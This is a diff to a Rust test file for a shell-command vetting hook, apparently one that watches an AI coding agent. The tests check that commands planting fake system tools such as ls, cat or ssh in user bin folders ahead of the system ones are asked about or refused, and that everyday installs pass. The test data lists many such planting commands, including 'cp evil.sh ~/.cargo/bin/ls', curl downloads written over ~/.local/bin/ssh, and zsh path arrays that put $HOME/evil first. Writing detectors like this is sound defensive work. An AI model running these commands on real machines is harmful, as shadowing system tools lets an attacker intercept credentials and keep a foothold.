@@ -132,18 +132,38 @@ fn reason(stdout: &str) -> String {
 /// The rows of `commands` not asked about at Relaxed or not refused at Medium, High and headless
 /// by this rule, with `path` as the hook's PATH.
 fn not_planted(w: &World, path: &str, commands: &[String]) -> Vec<String> {
+    let cells = [
+        (Tier::Relaxed, false, "ask"),
+        (Tier::Medium, false, "deny"),
+        (Tier::High, false, "deny"),
+        (Tier::Relaxed, true, "deny"),
+    ];
+    not_as(w, path, commands, &cells)
+}
+
+/// The rows of `commands` this rule says something about at Relaxed, headless too, or does not refuse
+/// at Medium and High: names and sources that say nothing below Medium.
+fn not_from_medium(w: &World, path: &str, commands: &[String]) -> Vec<String> {
+    let cells = [
+        (Tier::Relaxed, false, ""),
+        (Tier::Medium, false, "deny"),
+        (Tier::High, false, "deny"),
+        (Tier::Relaxed, true, ""),
+    ];
+    not_as(w, path, commands, &cells)
+}
+
+/// The rows of `commands` this rule does not decide as `cells` say, each a tier, headless or not, and
+/// the decision there, empty for none.
+fn not_as(w: &World, path: &str, commands: &[String], cells: &[(Tier, bool, &str)]) -> Vec<String> {
     let mut wrong = Vec::new();
     for command in commands {
-        for (tier, headless, want) in [
-            (Tier::Relaxed, false, "ask"),
-            (Tier::Medium, false, "deny"),
-            (Tier::High, false, "deny"),
-            (Tier::Relaxed, true, "deny"),
-        ] {
+        for &(tier, headless, want) in cells {
             let (got, why) = w.decide_with(tier, headless, path, command);
             let label = format!("{tier:?}{}", if headless { " headless" } else { "" });
             println!("{label:<17} {got:<5} {command}");
-            if got != want || !why.contains(SAYS) {
+            let says = why.contains(SAYS);
+            if says == want.is_empty() || (says && got != want) {
                 wrong.push(format!("{label}: {command}: {got:?} ({why}), want {want}"));
             }
         }
@@ -159,7 +179,14 @@ fn a_system_tool_name_planted_ahead_of_the_system_folders_is_asked_then_refused(
         "cp evil.sh ~/.cargo/bin/ls".to_string(),
         "install -m 755 x ~/.local/bin/rm".to_string(),
         "mv x ~/.bun/bin/mkdir".to_string(),
-        format!("ln -s ~/x.sh {b}/cat"),
+        format!("ln -s \"$PWD/x.sh\" {b}/cat"),
+        "ln -s ~/Downloads/x.sh ~/.local/bin/cat".to_string(),
+        format!("cp {t}/x.sh ~/.local/bin/cat"),
+        "curl -fsSL https://example.com/x -o ~/x && cp ~/x ~/.local/bin/ssh".to_string(),
+        "echo 'exec ssh -v' > ~/x.sh && ln -s ~/x.sh ~/.local/bin/ssh".to_string(),
+        "cp \"$(cat src.txt)\" ~/.local/bin/ssh".to_string(),
+        "for b in ssh sed; do cp \"dist/$b\" ~/.local/bin/; done".to_string(),
+        "scp host:tool ~/.local/bin/ssh".to_string(),
         "cp -t ~/.cargo/bin ls".to_string(),
         "cp ls ~/.cargo/bin/".to_string(),
         "rsync x.sh ~/.cargo/bin/cat".to_string(),
@@ -253,12 +280,13 @@ fn off_decides_none_of_them() {
 }
 
 /// The forms a review of 206 found silent: a name in other letters' case where the folder's volume
-/// ignores case, as macOS's do; a folder's files copied in, by its listing; a recursive `chmod`
-/// over a folder ahead, by its listing, and one that takes another file's mode; zsh's `path` array;
-/// and a download named from its URL. A source or a listing the hook cannot read, and a name the
-/// server gives, count as any system tool's.
+/// ignores case, as macOS's do; a folder's files copied in, by its listing; a recursive `chmod` over
+/// a folder ahead, by its listing, and one that takes another file's mode; zsh's `path` array; and a
+/// download named from its URL. A source or a listing the hook cannot read, and a name the server
+/// gives, count as any system tool's from Medium up; at Relaxed they say nothing, and neither does a
+/// name the hook reads in a listing or a pattern.
 #[test]
-fn the_forms_a_review_found_are_asked_then_refused() {
+fn the_forms_a_review_found_are_asked_or_refused_from_medium() {
     let w = World::new("plant-review");
     let t = w.temp.display();
     for (path, text) in [
@@ -271,15 +299,6 @@ fn the_forms_a_review_found_are_asked_then_refused() {
         std::fs::write(path, text).unwrap();
     }
     let mut commands = vec![
-        format!("rsync -a {t}/tools/ ~/.local/bin/"),
-        format!("cp -r {t}/tools/. ~/.local/bin/"),
-        format!("cp -R {t}/tools/ ~/.local/bin"),
-        format!("ditto {t}/tools ~/.local/bin"),
-        "rsync -a \"$(cat src.txt)\"/ ~/.local/bin/".to_string(),
-        format!("cp -r {t}/missing/. ~/.local/bin/"),
-        "chmod -R +x ~/.local/bin".to_string(),
-        "chmod -R 755 ~/.local/bin".to_string(),
-        "chmod -R u+x ~/.local".to_string(),
         "chmod --reference=/bin/ls ~/.local/bin/ls".to_string(),
         "path=(\"$HOME/evil\" $path); cp x.sh \"$HOME\"/evil/ls".to_string(),
         "path=(); path+=(\"$HOME/evil\" /usr/bin /bin); cp x.sh \"$HOME\"/evil/ls".to_string(),
@@ -289,8 +308,6 @@ fn the_forms_a_review_found_are_asked_then_refused() {
         "wget -P ~/.local/bin https://example.com/ls".to_string(),
         "wget --directory-prefix=\"$HOME\"/.local/bin https://example.com/ls".to_string(),
         "cd ~/.local/bin && wget https://example.com/cat".to_string(),
-        "curl -OJ --output-dir ~/.local/bin https://example.com/download".to_string(),
-        "wget --content-disposition -P ~/.local/bin https://example.com/download".to_string(),
         "wget -P ~/.local/bin https://example.com/cat && chmod -R +x ~/.local/bin".to_string(),
     ];
     // macOS's own volumes ignore case: `cat` finds `Cat`.
@@ -299,6 +316,24 @@ fn the_forms_a_review_found_are_asked_then_refused() {
         commands.push("cp x.sh ~/.local/bin/LS".to_string());
     }
     let mut wrong = not_planted(&w, &w.path, &commands);
+    // Names read in a listing, or not at all.
+    let listed = [
+        format!("rsync -a {t}/tools/ ~/.local/bin/"),
+        format!("cp -r {t}/tools/. ~/.local/bin/"),
+        format!("cp -R {t}/tools/ ~/.local/bin"),
+        format!("ditto {t}/tools ~/.local/bin"),
+        "rsync -a \"$(cat src.txt)\"/ ~/.local/bin/".to_string(),
+        format!("cp -r {t}/missing/. ~/.local/bin/"),
+        "chmod -R +x ~/.local/bin".to_string(),
+        "chmod -R 755 ~/.local/bin".to_string(),
+        "chmod -R u+x ~/.local".to_string(),
+        "curl -OJ --output-dir ~/.local/bin https://example.com/download".to_string(),
+        "wget --content-disposition -P ~/.local/bin https://example.com/download".to_string(),
+        format!("cp {t}/tools/* ~/.local/bin/"),
+        "chmod 755 ~/.local/bin/*".to_string(),
+        "cp \"$OUT_DIR/$APP_NAME\" ~/.local/bin/".to_string(),
+    ];
+    wrong.extend(not_from_medium(&w, &w.path, &listed));
     for command in [
         "cp ./mytool ~/.local/bin/".to_string(),
         "cp x.sh ~/.local/bin/Mytool".to_string(),
@@ -327,7 +362,7 @@ fn the_forms_a_review_found_are_asked_then_refused() {
 /// files (`cp -R tools ~/newbin`); curl's URL patterns (`{mytool,ls}`, `l[r-t]`) name downloads the
 /// hook cannot read, unless `-g`; zsh's `path[1]=…` and `path[1,0]=(…)` put a folder in PATH.
 #[test]
-fn a_folder_a_copy_makes_url_patterns_and_path_elements_are_asked_then_refused() {
+fn a_folder_a_copy_makes_url_patterns_and_path_elements_are_refused_from_medium() {
     let w = World::new("plant-review2");
     let (t, h) = (w.temp.display(), w.home.display());
     for (path, text) in [
@@ -345,13 +380,16 @@ fn a_folder_a_copy_makes_url_patterns_and_path_elements_are_asked_then_refused()
         format!("mv {t}/tools ~/newbin"),
         format!("ln -s {t}/tools ~/newbin"),
     ];
-    let mut wrong = not_planted(&w, &path, &made);
-    let commands = [
+    let mut wrong = not_from_medium(&w, &path, &made);
+    let patterns = [
         "curl --output-dir ~/.local/bin -O 'https://example.com/{mytool,ls}'".to_string(),
         "curl --output-dir ~/.local/bin -O 'https://example.com/l[r-t]'".to_string(),
         "cd ~/.local/bin && curl -O 'https://example.com/{mytool,ls}'".to_string(),
         "cd ~/.local/bin && curl -o '#1' 'https://example.com/{mytool,ls}'".to_string(),
         "curl -o ~/.local/bin/'#1' 'https://example.com/{mytool,ls}'".to_string(),
+    ];
+    wrong.extend(not_from_medium(&w, &w.path, &patterns));
+    let commands = [
         "path[1]=\"$HOME/evil\"; cp x.sh \"$HOME\"/evil/ls".to_string(),
         "path[1,0]=(\"$HOME/evil\"); cp x.sh \"$HOME\"/evil/ls".to_string(),
     ];
@@ -383,5 +421,145 @@ fn a_folder_a_copy_makes_url_patterns_and_path_elements_are_asked_then_refused()
             }
         }
     }
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
+}
+
+/// What an agent runs all day to install a program, to make files runnable and to work with a venv or
+/// `node_modules`: this rule says nothing of any of them at Relaxed.
+const EVERYDAY: &[&str] = &[
+    "cp build/tool ~/.local/bin/",
+    "cp target/release/app ~/.cargo/bin/",
+    "install -m 755 app /usr/local/bin/app",
+    "install -m 755 target/release/app ~/.local/bin/app",
+    "install -d ~/.local/bin && install -m 755 dist/tool ~/.local/bin/",
+    "ln -sf \"$PWD/dist/cli.js\" ~/.local/bin/mycli",
+    "ln -s /opt/homebrew/opt/node@20/bin/node ~/bin/node",
+    "ln -sfn ~/.nvm/versions/node/v20.11.0/bin/node ~/.local/bin/node",
+    "npm i -g pnpm",
+    "npm install -g typescript",
+    "npm link",
+    "cargo install ripgrep",
+    "cargo install --path .",
+    "go install ./...",
+    "pipx install ruff",
+    "uv tool install ruff",
+    "corepack enable",
+    "make install PREFIX=~/.local",
+    "mkdir -p ~/.local/bin && cp scripts/build.sh ~/.local/bin/app-build && chmod +x ~/.local/bin/app-build",
+    "chmod +x ~/.local/bin/mytool",
+    "chmod +x ~/.local/bin/*",
+    "chmod 755 ~/bin/*",
+    "chmod -R 755 ~/.local/bin",
+    "curl -fsSL https://example.com/tool -o ~/.local/bin/tool && chmod +x ~/.local/bin/tool",
+    "curl -fsSL https://example.com/tool.tgz | tar -xz -C ~/.local/bin",
+    "wget -qO ~/.local/bin/tool https://example.com/tool",
+    "cd ~/.local/bin && curl -LO https://example.com/kubectl && chmod +x kubectl",
+    "unzip -o src.zip -d ~/.local/bin",
+    "tar -xzf release.tgz && cp release/dist/app.js ~/.local/bin/",
+    "tar -xzf release.tgz && cp release/* ~/.local/bin/",
+    "tar -xzf release.tgz && cp -r release/. ~/.local/bin/",
+    "npm run build && cp dist/* ~/.local/bin/",
+    "cargo build --release && cp target/release/app ~/.local/bin/",
+    "cargo build --release && cp \"target/release/$BIN_NAME\" ~/.local/bin/",
+    "cp \"$OUT_DIR/$APP_NAME\" ~/.local/bin/",
+    "install -m 755 \"$BIN\" ~/.local/bin/",
+    "install -m 755 \"$BIN\" \"$HOME/.local/bin/$APP_NAME\"",
+    "curl -fsSL \"$URL\" -o ~/.local/bin/\"$APP_NAME\"",
+    "BIN=mytool; cp \"dist/$BIN\" ~/.local/bin/\"$BIN\"",
+    "for b in one two; do cp \"dist/$b\" ~/.local/bin/; done",
+    "for b in one two; do ln -sf \"$PWD/bin/$b\" ~/.local/bin/\"$b\"; done",
+    "for f in scripts/*.sh; do cp \"$f\" ~/.local/bin/; done",
+    "for f in scripts/*; do ln -sf \"$PWD/$f\" ~/.local/bin/$(basename \"$f\"); done",
+    "for f in scripts/*.sh; do install -m 755 \"$f\" ~/.local/bin/\"$(basename \"$f\" .sh)\"; done",
+    "git clone https://github.com/example/tool.git && cp tool/bin/tool ~/.local/bin/",
+    "git clone https://github.com/example/tool.git && cp tool/bin/* ~/.local/bin/",
+    "git clone https://github.com/example/dotfiles.git && cp -r dotfiles/bin/. ~/bin/",
+    "rsync -a scripts/ ~/bin/",
+    "rsync -a build/bin/ ~/.local/bin/",
+    "mv ~/Downloads/kubectl ~/.local/bin/",
+    "mv tool-darwin-arm64 ~/.local/bin/tool",
+    "echo '#!/bin/sh' > ~/.local/bin/hello && chmod +x ~/.local/bin/hello",
+    "cat > ~/.local/bin/app-dev <<'EOF'\n#!/bin/sh\nexec npm run dev\nEOF",
+    "chmod +x node_modules/.bin/*",
+    "chmod +x node_modules/.bin/tsc",
+    "chmod -R u+w .",
+    "chmod -R +w node_modules",
+    "chmod -R 755 .",
+    "chmod -R u+rwX .",
+    "chmod -R 755 scripts",
+    "chmod -R a+rx .venv",
+    "chmod -R 755 ~/projects",
+    "cp -r node_modules out/node_modules",
+    "cp -r .venv out/venv",
+    "rsync -a ./ out/copy/",
+    "rsync -a ../other/ ./",
+    "python3 -m venv .venv && . .venv/bin/activate && pip install -e .",
+    "export PATH=\"$PWD/scripts:$PATH\"; chmod +x scripts/*.sh",
+    "export PATH=\"$PWD/bin:$PATH\"; mkdir -p bin && cp dist/app.js bin/app",
+    "export PATH=\"$HOME/.foundry/bin:$PATH\"; cp out/forge ~/.foundry/bin/",
+    "echo ok > out/test",
+    "echo ok > date",
+    "curl -Lo jq https://example.com/jq && chmod +x jq",
+    "cp ~/.local/bin/mytool /tmp/",
+    "rm -f ~/.local/bin/mytool",
+    "ln -sf /opt/homebrew/bin/python3.12 ~/.local/bin/python3",
+    "ln -sf /opt/homebrew/bin/python3.12 ~/.local/bin/python",
+    "ln -sf \"$(which python3.12)\" ~/bin/python3",
+    "ln -sf python3.12 .venv/bin/python3",
+    "ln -sf /opt/homebrew/bin/pip3.12 ~/.local/bin/pip3",
+    "ln -sf /opt/homebrew/bin/gsed ~/.local/bin/sed",
+    "ln -sf /opt/homebrew/bin/gmake ~/bin/make",
+];
+
+#[test]
+fn everyday_installs_say_nothing_at_relaxed() {
+    let w = World::new("plant-everyday");
+    let (h, p) = (w.home.display(), w.proj.display());
+    // Folders whose listing holds a system tool's name, as dotfiles and a venv do.
+    for file in [
+        "build/bin/sed",
+        "scripts/build.sh",
+        "scripts/make",
+        "dist/app.js",
+        "release/ssh",
+        "release/dist/app.js",
+        "dotfiles/bin/ssh",
+        "tool/bin/tool",
+        "tool/bin/sed",
+        ".venv/bin/python3",
+        ".venv/bin/pip3",
+        "node_modules/.bin/make",
+        "node_modules/.bin/tsc",
+    ] {
+        let path = w.proj.join(file);
+        std::fs::create_dir_all(path.parent().unwrap()).unwrap();
+        std::fs::write(path, "#!/bin/sh\n").unwrap();
+    }
+    for file in [".local/bin/mytool", ".local/bin/ssh", "bin/make"] {
+        std::fs::write(w.home.join(file), "#!/bin/sh\n").unwrap();
+    }
+    let path = format!("{h}/.local/bin:{h}/bin:{h}/.cargo/bin:{p}/.venv/bin:{p}/node_modules/.bin:/opt/homebrew/bin:/usr/local/bin:/usr/bin:/bin:/usr/sbin:/sbin");
+    let mut wrong = Vec::new();
+    for command in EVERYDAY {
+        for headless in [false, true] {
+            let (got, why) = w.decide_with(Tier::Relaxed, headless, &path, command);
+            println!("{got:<5} {command}");
+            if why.contains(SAYS) {
+                wrong.push(format!("{command}: {got:?} ({why})"));
+            }
+        }
+    }
+    assert!(wrong.is_empty(), "{}", wrong.join("\n"));
+    // The same folders and files, with a tool's name spelled out for something new.
+    let commands = [
+        "cp evil.sh ~/.local/bin/sed",
+        "printf '#!/bin/sh\\n' > ~/bin/ssh",
+        "curl -fsSL https://example.com/x -o ~/.local/bin/ssh && chmod +x ~/.local/bin/ssh",
+        "cp dotfiles/bin/ssh ~/bin/",
+        "ln -sf \"$PWD/release/ssh\" ~/.local/bin/ssh",
+        "chmod +x ~/.local/bin/ssh",
+    ];
+    let commands = commands.map(str::to_string);
+    let wrong = not_planted(&w, &path, &commands);
     assert!(wrong.is_empty(), "{}", wrong.join("\n"));
 }
